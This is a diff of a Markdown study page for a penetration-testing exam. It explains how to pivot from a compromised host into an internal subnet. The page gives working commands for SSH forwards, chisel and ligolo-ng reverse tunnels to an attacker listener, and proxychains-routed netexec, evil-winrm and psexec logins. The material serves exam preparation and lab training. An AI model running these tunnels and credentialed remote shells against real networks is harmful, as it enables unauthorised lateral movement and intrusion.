@@ -2,92 +2,76 @@
 
 [← Back to index](../README.md)
 
-> When a compromised host can reach an internal subnet you can't, tunnel through it. **The exam may require pivoting** (commonly into the AD set). Re-run enumeration against internal hosts once the tunnel is up.
+Pivoting is simple once you hold the mental model: **you've compromised a machine that can see a network you can't, so you turn that machine into a relay** and reach the hidden network *through* it. The AD set commonly lives behind such a boundary, so pivoting is frequently required to finish the exam. The hard part isn't the tools — it's noticing you *need* to pivot, and then re-running your whole methodology against the newly-reachable hosts.
 
-## Spot the need
+## Step 1 — notice the second network
 
+The moment you get a shell, check whether this host straddles two networks. If it has a second NIC or an ARP cache full of IPs you can't reach from Kali, there's a hidden subnet.
 ```bash
-# on the pivot host: find a second NIC / internal subnet
-ip a ; ip route ; arp -a                 # Linux
-ipconfig /all ; route print ; arp -a     # Windows
-# find live internal hosts from the pivot
+ip a ; ip route ; arp -a          # Linux
+ipconfig /all ; route print ; arp -a   # Windows
+# sweep the internal range from the pivot:
 for i in $(seq 1 254); do ping -c1 -W1 10.10.20.$i >/dev/null && echo 10.10.20.$i up; done
 ```
+**Reasoning:** a `10.10.20.x` address on the pivot when Kali is on `10.10.14.x` means an internal subnet only the pivot can reach. Those internal hosts are your next targets — but your tools on Kali can't touch them yet. That's the cue to tunnel.
 
-## SSH (when you have SSH creds on the pivot)
+## Step 2 — choose a tunnel
 
-```bash
-# local forward: reach ONE internal port via your localhost
-ssh -L 8080:10.10.20.5:80 user@$PIVOT        # kali:8080 -> internal:80
-# dynamic (SOCKS) proxy: reach the WHOLE subnet via proxychains
-ssh -D 1080 user@$PIVOT                        # then set socks5 127.0.0.1 1080 in /etc/proxychains4.conf
-proxychains nmap -sT -Pn -p445,3389 10.10.20.5
-# remote forward: bring an internal port back to Kali (pivot can reach you)
-ssh -R 1080 user@$PIVOT                         # reverse SOCKS
+```mermaid
+flowchart TD
+  A["compromised pivot sees internal subnet"] --> B{"have SSH creds on the pivot?"}
+  B -->|yes| C["ssh -D (SOCKS) or -L (one port)"]
+  B -->|no| D["upload a tunneling agent: chisel or ligolo"]
+  C --> E["reach internal hosts"]
+  D --> E
+  E --> F["re-run nmap + enumeration on internal targets"]
 ```
 
-## Chisel (no SSH — upload a static binary)
-
+### SSH (when you have SSH creds on the pivot)
+**Why it works:** SSH can forward traffic. A *dynamic* forward (`-D`) turns SSH into a SOCKS proxy — a general doorway into everything the pivot can reach.
 ```bash
-# Kali (server, reverse SOCKS)
+ssh -D 1080 user@$PIVOT            # SOCKS proxy on your localhost:1080 into the pivot's networks
+ssh -L 8080:10.10.20.5:80 user@$PIVOT   # local forward: just ONE internal port -> your localhost:8080
+ssh -R 1080 user@$PIVOT            # reverse SOCKS: when the pivot can reach YOU but not vice versa
+```
+
+### Chisel (no SSH — upload a static binary)
+**Why:** most pivots don't hand you SSH. Chisel is a single static binary you drop on the pivot that builds a tunnel back to Kali — a reverse SOCKS proxy over HTTP.
+```bash
+# Kali (server):
 ./chisel server -p 8000 --reverse
-# on the pivot (client) -> gives Kali a SOCKS proxy on 1080 into the pivot's networks
+# on the pivot (client) -> gives Kali SOCKS on 1080 into the pivot's networks:
 ./chisel client $LHOST:8000 R:socks
-# then: proxychains <tool> <internal_ip>
-# single port instead of SOCKS:
-./chisel client $LHOST:8000 R:3389:10.10.20.5:3389     # kali:3389 -> internal RDP
+# or forward a single port:
+./chisel client $LHOST:8000 R:3389:10.10.20.5:3389
 ```
 
-## Ligolo-ng (cleanest for full subnet access)
-
+### Ligolo-ng (cleanest — routes a whole subnet natively)
+**Why it's better:** ligolo creates a virtual interface on Kali and *routes* the internal subnet through it — so your tools hit `10.10.20.x` **natively**, no `proxychains`, no SOCKS quirks with DNS/UDP.
 ```bash
-# Kali: create the tun interface + listener
+# Kali:
 sudo ip tuntap add user $(whoami) mode tun ligolo; sudo ip link set ligolo up
 ./proxy -selfcert -laddr 0.0.0.0:11601
-# on the pivot (agent):
+# pivot (agent):
 ./agent -connect $LHOST:11601 -ignore-cert
-# in the proxy console: session -> pick agent -> start_tunnel
-# Kali: route the internal subnet through ligolo (no proxychains needed!)
-sudo ip route add 10.10.20.0/24 dev ligolo
-# now tools hit 10.10.20.x natively
+# in the proxy console: session -> start_tunnel ; then on Kali:
+sudo ip route add 10.10.20.0/24 dev ligolo      # now nmap/netexec/evil-winrm hit the subnet directly
 ```
 
-## proxychains usage
+## Step 3 — use the tunnel (and the #1 gotcha)
 
+Through a SOCKS proxy (ssh -D / chisel), route tools with `proxychains`:
 ```bash
-# /etc/proxychains4.conf  ->  socks5 127.0.0.1 1080   (use quiet mode: set 'quiet_mode')
 proxychains nmap -sT -Pn -p- 10.10.20.5
 proxychains netexec smb 10.10.20.5 -u $USER -p $PASS
 proxychains evil-winrm -i 10.10.20.5 -u $USER -p $PASS
 proxychains impacket-psexec $DOMAIN/$USER:$PASS@10.10.20.5
 ```
+> **The gotcha that wastes hours:** through SOCKS you **must** use `nmap -sT -Pn` — a SOCKS proxy only carries full TCP connections, so SYN scans (`-sS`), UDP, and ICMP ping **do not work**. Ping will say hosts are down when they're up; test a TCP port instead. Ligolo's native routing avoids this entirely, which is why it's preferred.
 
-## Windows pivot port forward (plink / netsh)
+## Then: start over
 
-```powershell
-# netsh portproxy (admin) — expose internal port on the pivot
-netsh interface portproxy add v4tov4 listenport=3389 listenaddress=0.0.0.0 connectport=3389 connectaddress=10.10.20.5
-# plink reverse SSH back to Kali
-plink.exe -R 1080 -N -ssh user@$LHOST
-```
+Once the tunnel is up, the internal host is just a new target — **re-run your whole methodology against it** from [port scanning](../enumeration/nmap-port-scanning.md) onward. This is the mindset again: new reachability = new enumeration. The internal AD hosts get the same full treatment as the first box.
 
-## Decision flow
-
-```mermaid
-flowchart TD
-  A["compromised pivot host"] --> B["find internal subnet (ip/route/arp)"]
-  B --> C{"have SSH creds on pivot?"}
-  C -->|yes| D["ssh -D SOCKS / -L port"]
-  C -->|no| E["upload chisel or ligolo agent"]
-  D --> F["proxychains / native route -> internal hosts"]
-  E --> F
-  F --> G["re-run nmap + enum on internal targets (-sT -Pn)"]
-  G --> H["foothold internal host -> repeat"]
-```
-
-## Gotchas
-
-- Through a SOCKS proxy use **TCP connect** scans only: `nmap -sT -Pn` (no `-sS`, no UDP, no ping).
-- ICMP won't traverse SOCKS — don't rely on ping to check "up"; try a TCP port instead.
-- Ligolo's native routing avoids proxychains quirks (DNS, UDP) — prefer it when you can run the agent.
-- Keep tunnels alive: run the agent/listener in the background and monitor; losing the pivot drops all internal access.
+## Keep the pivot alive
+Your access to the entire internal network depends on that one tunnel. Run the agent/listener in the background, and if the pivot host reboots or the shell dies, you lose everything behind it — re-establish the foothold and the tunnel first before doing anything else.
